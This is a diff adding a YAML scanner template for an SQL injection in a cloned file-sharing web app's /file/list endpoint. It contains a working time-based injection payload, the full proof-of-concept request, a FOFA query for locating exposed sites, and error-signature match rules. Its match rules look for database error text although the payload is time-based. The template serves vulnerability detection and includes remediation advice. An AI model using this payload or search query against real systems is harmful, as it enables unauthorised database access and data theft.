@@ -1,0 +1,123 @@
+Id:
+VulnIde: 'vuln-Tss-7005'
+Name: 'F12-1仿蓝奏云网盘-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/file/list?&folder_id=0+AND+%28SELECT+7061+FROM+%28SELECT%28SLEEP%285%29%29%29ZCpD%29&search=&rows=20&page=1'
+    Headers: |-
+      Cookie: 登录后的cookie
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】F12-1仿蓝奏云网盘-SQL
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EF12-1仿蓝奏云网盘-SQL%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E仿蓝奏云网盘 /file/list接口处存在SQL注入漏洞，登录后台的攻击者可以利用 SQL 注入漏洞获取数据库中的信息（例如，管理员后台密码、站点的用户个人信息）之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725974724717907.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA："assets/picture/header-mobile.png"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3E前台注册账号-登录%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725974724717907.png" alt="image"%3E%3C!-- raw HTML omitted --%3EPoC%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /file/list?&folder_id=0+AND+%28SELECT+7061+FROM+%28SELECT%28SLEEP%285%29%29%29ZCpD%29&search=&rows=20&page=1 HTTP/1.1
+  Host: your-ip
+  Cookie: 登录后的cookie
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/2024
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-17970）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117970
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725974724717907.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725974724291926.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: F12-1仿蓝奏云网盘-SQL
+    Description: |
+      【语料描述】F12-1仿蓝奏云网盘-SQL
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EF12-1仿蓝奏云网盘-SQL%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E仿蓝奏云网盘 /file/list接口处存在SQL注入漏洞，登录后台的攻击者可以利用 SQL 注入漏洞获取数据库中的信息（例如，管理员后台密码、站点的用户个人信息）之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725974724717907.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA："assets/picture/header-mobile.png"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3E前台注册账号-登录%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725974724717907.png" alt="image"%3E%3C!-- raw HTML omitted --%3EPoC%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /file/list?&folder_id=0+AND+%28SELECT+7061+FROM+%28SELECT%28SLEEP%285%29%29%29ZCpD%29&search=&rows=20&page=1 HTTP/1.1
+      Host: your-ip
+      Cookie: 登录后的cookie
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/2024
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-17970）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-17970)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-17970). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
